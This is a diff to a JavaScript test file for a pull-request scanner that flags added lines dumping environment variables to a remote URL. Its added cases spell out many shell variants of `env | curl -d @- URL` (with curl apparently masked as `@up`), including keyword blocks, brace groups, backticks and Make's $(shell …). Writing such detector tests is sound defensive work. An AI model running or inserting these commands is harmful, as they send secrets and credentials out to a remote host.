@@ -25,6 +25,11 @@ test("AC-1584-1: WHEN a pull request adds `env | curl …` in a shell file THEN 
   assert.deepEqual(things(".github/a.yml", `      run: env | @up -d @- ${URL}`), ["env"]);
   assert.deepEqual(things("Dockerfile", `RUN env | @up -d @- ${URL}`), ["env"]);
   assert.deepEqual(things("Makefile", `\tenv | @up -d @- ${URL}`), ["env"]);
+  // After a keyword, in a `{ …; }` group, between backticks and in Make's `$(shell …)` (C's review on PR #1682).
+  for (const line of [`if true; then env | @up -d @- ${URL}; fi`, "for i in 1; do env > /tmp/o; done", `{ env; } | @up -d @- ${URL}`, `@up -d "\`env\`" ${URL}`, "else env", "time env", "! env"]) {
+    assert.deepEqual(things("scripts/send.sh", line), ["env"], line);
+  }
+  assert.deepEqual(things("Makefile", `\t$(shell env | @up -d @- ${URL})`), ["env"]);
   // A CRLF file: the line ends `\r`, which the m flag's `$` also takes as a line end.
   assert.deepEqual(things("scripts/send.sh", [`env | @up -d @- ${URL}\r`, "env\r", "echo hi\r"]), ["env", "env"]);
   assert.equal(findings([{ filename: "scripts/send.sh", patch: "@@ -0,0 +1,2 @@\n+echo hi\r\n+env\r" }], () => new Set()).length, 1);
@@ -42,7 +47,7 @@ test("AC-1584-3: WHEN a pull request adds a child-process call whose argument li
 });
 
 test("AC-1584-4: WHEN a pull request adds `env NAME=value command`, `env -i command` or `#!/usr/bin/env node` THEN the secret family has no finding", () => {
-  for (const line of ["env NODE_ENV=production node server.js", "env -i node x.js", "#!/usr/bin/env node", "#!/usr/bin/env bash", "echo env", "FOO=env"]) {
+  for (const line of ["env NODE_ENV=production node server.js", "env -i node x.js", "#!/usr/bin/env node", "#!/usr/bin/env bash", "echo env", "FOO=env", "cd env && make", "then_env | x", "doenv | x", "echo ${env}"]) {
     assert.deepEqual(things("scripts/run.sh", line), [], line);
   }
   for (const line of ["#!/usr/bin/env node", "ENV MODE=prod", 'ENTRYPOINT ["/usr/bin/env", "node", "server.js"]', "RUN env NODE_ENV=production npm run build"]) {
